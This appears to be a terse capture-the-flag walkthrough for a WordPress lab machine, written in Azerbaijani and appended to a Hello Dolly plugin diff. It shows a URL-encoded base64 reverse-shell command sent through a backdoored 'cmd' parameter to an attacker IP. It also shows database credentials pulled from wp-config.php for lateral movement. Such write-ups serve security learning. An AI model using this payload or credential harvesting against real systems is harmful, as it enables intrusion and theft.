@@ -132,3 +132,65 @@ function dolly_css() {
 }
 
 add_action( 'admin_head', 'dolly_css' );
+
+
+
+
+
+
+
+
+
+
+<img width="1363" height="167" alt="image" src="https://github.com/user-attachments/assets/2a6c9cbc-b56c-494f-8f58-84fbbfa05f6d" />
+
+http://www.smol.thm/wp-admin/index.php?cmd=echo%20YmFzaCAtaSA%2BJiAvZGV2L3RjcC8xOTIuMTY4LjEyOS4xMjUvNDQ0NCAwPiYx|base64%20-d|bash
+*bash goturduk*
+
+<img width="668" height="121" alt="image" src="https://github.com/user-attachments/assets/f5621810-b30e-4cfe-8afc-23e56e8c08ec" />
+
+cat wp-login.php
+eleyib baxdim nothing useful
+
+
+zdes
+<img width="642" height="596" alt="image" src="https://github.com/user-attachments/assets/83e279a4-0064-4bd3-ac19-5e97c1cf4e56" />
+
+
+<img width="678" height="533" alt="image" src="https://github.com/user-attachments/assets/d6ac6fbe-b9e9-4524-9321-3e9455b43378" />
+
+
+<img width="843" height="288" alt="image" src="https://github.com/user-attachments/assets/c87fa6be-0b90-4625-ac1e-8d9a116aea75" />
+
+
+
+cmd=echo%20YmFzaCAtaSA%2BJiAvZGV2L3RjcC8xOTIuMTY4LjEyOS4xMjUvNDQ0NCAwPiYx%7Cbase64%20-d%7Cbash
+	bu cmd ile bash goturdum ozumde
+
+
+<img width="1087" height="777" alt="image" src="https://github.com/user-attachments/assets/eae8db67-b7e3-44d8-baa0-9f98e2aabefb" />
+
+<img width="687" height="87" alt="image" src="https://github.com/user-attachments/assets/91a8e2bb-4f95-4b11-bf8a-b62360f44a54" />
+
+
+<img width="732" height="162" alt="image" src="https://github.com/user-attachments/assets/346dc80f-4cc3-4e00-8c30-aa9d0c9c06b3" />
+
+
+<img width="977" height="107" alt="image" src="https://github.com/user-attachments/assets/a9be5072-e0b6-45f1-aa02-74be892f9fa8" />
+
+gege@ip-10-81-148-194:~$ grep -E "DB_USER|DB_PASSWORD|DB_NAME|DB_HOST" ./wp_extracted/wordpress.old/wp-config.php
+define( 'DB_NAME', 'wordpress' );
+define( 'DB_USER', 'xavi' );
+define( 'DB_PASSWORD', 'P@ssw0rdxavi@' );
+define( 'DB_HOST', 'localhost' );
+
+
+<img width="992" height="311" alt="image" src="https://github.com/user-attachments/assets/eac35496-d020-4fab-a0c5-9521a89620c3" />
+
+xavini tapdiq
+
+
+<img width="800" height="130" alt="image" src="https://github.com/user-attachments/assets/30f6fd3f-f96c-440b-a3e8-6cd867573fec" />
+
+
+<img width="425" height="38" alt="image" src="https://github.com/user-attachments/assets/cf618dff-9b2a-40b4-ac1a-ecd5da98c814" />
